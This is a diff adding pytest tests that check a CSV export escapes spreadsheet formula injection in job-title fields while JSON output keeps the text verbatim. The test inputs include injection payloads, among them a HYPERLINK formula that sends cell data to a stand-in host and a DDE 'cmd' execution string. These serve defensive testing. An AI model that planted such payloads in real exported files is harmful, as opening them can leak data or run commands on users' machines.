@@ -222,6 +222,40 @@ class TestWriters:
         stream.seek(0)
         assert next(csv.DictReader(stream))["first_name"] == ""
 
+    @pytest.mark.parametrize("title", [
+        '=HYPERLINK("https://x.test/?"&A2,"Click")', "+cmd|' /C calc'!A0", "-2+3",
+        "@SUM(1,1)", "\t=1+1", "\r=1+1",
+    ])
+    def test_a_cell_a_spreadsheet_would_run_is_written_as_text(self, site_config, title):
+        """A job title is whatever the person typed on LinkedIn."""
+        _deal(site_config, job_title=title, reason="=1+1")
+        for write in (lambda stream: export.write_csv(export.lead_records(), stream),
+                      lambda stream: export.IncrementalWriter(stream, as_json=False).write(
+                          next(iter(export.lead_records())))):
+            stream = io.StringIO()
+            write(stream)
+            stream.seek(0)
+            row = next(csv.DictReader(stream))
+            assert (row["title"], row["reason"]) == ("'" + title, "'=1+1")
+
+    def test_json_keeps_the_text_verbatim(self, site_config):
+        """JSON is the faithful record; only the spreadsheet projection is defused."""
+        _deal(site_config, job_title="=1+1")
+        stream = io.StringIO()
+
+        export.write_json_lines(export.lead_records(), stream)
+
+        assert json.loads(stream.getvalue())["title"] == "=1+1"
+
+    def test_ordinary_text_is_untouched(self, site_config):
+        _deal(site_config, job_title="Head of R&D - EMEA")
+        stream = io.StringIO()
+
+        export.write_csv(export.lead_records(), stream)
+
+        stream.seek(0)
+        assert next(csv.DictReader(stream))["title"] == "Head of R&D - EMEA"
+
     def test_the_row_count_is_reported(self, site_config):
         _deal(site_config)
         _deal(site_config, email="second@acme.com")
